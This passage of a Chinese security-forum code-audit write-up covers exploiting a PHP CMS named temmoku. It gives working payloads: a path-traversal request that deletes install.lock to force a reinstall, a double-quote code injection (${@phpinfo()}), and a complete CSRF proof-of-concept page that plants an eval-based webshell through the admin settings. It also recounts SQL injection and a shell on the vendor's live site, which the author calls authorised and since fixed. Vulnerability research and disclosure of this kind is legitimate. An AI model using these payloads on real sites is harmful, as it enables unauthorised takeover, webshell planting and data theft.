+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2007/20071710397931e8a3a5c9a77c.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2007/20071710397931e8a3a5c9a77c.png" class="size-full visible animated" width="480px"></a></div><br>
+<strong><font size="4">0x06 前台任意文件删除漏洞（可重装整站）</font></strong><br>
+我们从了解框架整个结构时，发现检查验证是通过判断app/conf/install.lock来使网站是否安装的，如果存在任意文件删除漏洞，那么攻击者即可直接将目标点网站重装。<br>
+而删除文件的函数为unlink()函数，我们全局搜索一下，看一下前台哪些地方调用了unlink函数。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2007/200717103998ead9a123df817c.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2007/200717103998ead9a123df817c.png" class="size-full visible animated" width="480px"></a></div><br>
+我们看到该成员方法有形式参数，那么我们在本类看一下哪里调用了img_move方法<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2007/2007171039a97bc7b005c450f4.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2007/2007171039a97bc7b005c450f4.png" class="size-full visible animated" width="480px"></a></div><br>
+直接将$_POST['idcard_zheng']传入进来，下面我们回来img_move方法看一下程序有没有做过滤之类的。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2007/2007171040ba9e46a95d7689bb.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2007/2007171040ba9e46a95d7689bb.png" class="size-full visible animated" width="480px"></a></div><br>
+使用strpos以及stristr进行验证是否在tmp目录下，strpos函数返回字符串的位置，stristr返回/tmp的剩余部分，我们可以这样构造进行绕过：idcard_zheng=tmp/../../app/conf/install.lock<br>
+构造HTTP请求包：<div id="code5"><pre><code>POST /?temmoku_dirs=user/renzheng/index&amp;type=idcard HTTP/1.1<br>
+Host: [url]www.temmoku.com[/url]<br>
+Content-Type: application/x-www-form-urlencoded<br>
+Cookie:用户的COOKIE<br>
+Connection: close<br>
+Content-Length: 48<br>
+<br>
+step=post&amp;_type=1&amp;idcard_zheng=tmp/../../app/conf/install.lock</code></pre></div>运行结果：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2007/2007171040232cae845c42394d.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2007/2007171040232cae845c42394d.png" class="size-full visible animated" width="480px"></a></div><br>
+再次请求index.php<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2007/200717104032425d94b74e174d.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2007/200717104032425d94b74e174d.png" class="size-full visible animated" width="480px"></a></div><br>
+成功进入安装向导<br>
+<strong><font size="4">0x07 双引号解析漏洞导致的后台GETSHELL</font></strong><br>
+我们之前了解MVC框架时，有了解到/app/conf/文件夹下的所有内容都会被包含，笔者在这里简单翻了翻看到./app/conf/setting.php文件中以双引号保存值<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2007/2007171041049cb89e69cff6ef.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2007/2007171041049cb89e69cff6ef.png" class="size-full visible animated" width="480px"></a></div><br>
+这些配置可以从后台进行配置。<br>
+在?temmoku_dirs=/admin/setting/article中我们可以看到配置项。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2007/20071710417744183adb448e58.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2007/20071710417744183adb448e58.png" class="size-full visible animated" width="480px"></a></div><br>
+我们将它改为attachment${@phpinfo()}，如图：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2007/2007171041fedec51be68fdf54.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2007/2007171041fedec51be68fdf54.png" class="size-full visible animated" width="480px"></a></div><br>
+Phpinfo：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2007/20071710424640c8f4e1c800fb.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2007/20071710424640c8f4e1c800fb.png" class="size-full visible animated" width="480px"></a></div><br>
+Phpinfo成功被双引号所解析。<br>
+<strong><font size="4">0x08 CSRF钓鱼管理员直接GETSHELL</font></strong><br>
+因为双引号解析漏洞在后台，同时只需要一个简单带有管理员COOKIE的HTTP请求就可以完成攻击演练。我们当然不想让它这么鸡肋的活着，同时我们在了解框架时，整个框架没有对CSRF进行防护。那么我们可以由此漏洞搭配CSRF来使漏洞更加易于利用。<br>
+笔者编写了如下POC进行测试：<div id="code6"><pre><code>&lt;?php<br>
+$url = 'http://192.168.1.6/';<br>
+?&gt;<br>
+&lt;!DOCTYPE html&gt;<br>
+&lt;html&gt;<br>
+&lt;head&gt;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &lt;title&gt;&lt;/title&gt;<br>
+&lt;/head&gt;<br>
+&lt;body&gt;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &lt;form action="&lt;?php echo $url;?&gt;/index.php?temmoku_dirs=/admin/setting/article" method="post" id="form"&gt;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &lt;input type="hidden" name="web[articletimedir]" value="Y/m/d/"&gt;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &lt;input type="hidden" name="web[articledirclass]" value="1"&gt;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &lt;input type="hidden" name="web[function_m]" value="1"&gt;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &lt;input type="hidden" name="web[upfiles_catalog]" value="attachment${@eval($_POST[c])}"&gt;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &lt;input type="hidden" name="web[images_get_down]" value="1"&gt;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &lt;input type="hidden" name="web[content_del_link]" value="1"&gt;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &lt;input type="hidden" name="web[content_link_white_list]" value=""&gt;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &lt;input type="hidden" name="step" value="post"&gt;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &lt;/form&gt;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &lt;script type="text/javascript"&gt;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; var oForm = document.getElementById('form');<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; oForm.submit();<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; window.location = "&lt;?php echo $url;?&gt;";<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &lt;/script&gt;<br>
+&lt;/body&gt;<br>
+&lt;/html&gt;</code></pre></div>放置在攻击者的WEB服务器上，在第二行可以定义目标站点，然后构造URL使管理员点击。<br>
+当管理员在后台登录的状态下打开即可直接修改setting.php文件，将${@eval($_POST[c])写入文件中，攻击者可以连接index.php密码c进行管理webshell。<br>
+<strong><font size="4">0x09 官网检测</font></strong><br>
+代码审计完成后笔者发现官网就是使用的该系统，并开启了用户注册功能。联系上站长得到授权后笔者将漏洞详情写到本篇文章中进行分享。（现官网已修复）<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2007/20071710426928fcbf5e361645.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2007/20071710426928fcbf5e361645.png" class="size-full visible animated" width="480px"></a></div><br>
+我们代码审计过程中有挖掘到只需要前台正常用户权限就可以进行SQL注入的漏洞。笔者在官网中发现开启DEBUG模式，我们进行报错注入，看一下是否可以注入user()函数的信息。<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2007/20071710423c1e618678068b60.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2007/20071710423c1e618678068b60.png" class="size-full visible animated" width="480px"></a></div><br>
+读取后台账户密码进入后台<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2007/20071710436ed74365fa99b084.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2007/20071710436ed74365fa99b084.png" class="size-full visible animated" width="480px"></a></div><br>
+进入后台后：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2007/2007171043efee1834d94a71e0.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2007/2007171043efee1834d94a71e0.png" class="size-full visible animated" width="480px"></a></div><br>
+使用我们后台的getshell方法<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2007/2007171043065959e24318f3a9.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2007/2007171043065959e24318f3a9.png" class="size-full visible animated" width="480px"></a></div><br>
+Getshell：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2007/2007171044d0054b95726f1aa4.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2007/2007171044d0054b95726f1aa4.png" class="size-full visible animated" width="480px"></a></div><br>
+<strong><font size="4">0x10 其他GETSHELL点</font></strong><br>
+白盒审计虽然比较系统化，但与黑盒进行搭配才可以达到最完美的效果。<br>
+比如我们在后台随便浏览一下，如图：<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2007/2007171044c305bbcc9b6bc826.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2007/2007171044c305bbcc9b6bc826.png" class="size-full visible animated" width="480px"></a></div><br>
+我们就可以非常轻松的访问每个功能模块，对其fuzz的同时再次进行代码审计，可以达到出乎意料的效率。<br>
+<strong><font size="4">0x11 尾巴</font></strong><br>
+老规矩，顶帖跟lz免费py！！！<br>
+<br>
+自评TCV:4</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Web-articles.html">Web安全</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/01/20/29_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-12029.html"><span class="gif_sparkles" style="color: #000000; text-shadow: 2px 2px 5px #00FF00; font-weight: 800;">heihu577</span></a><span class="posts">67篇文章</span><span class="posts">689篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
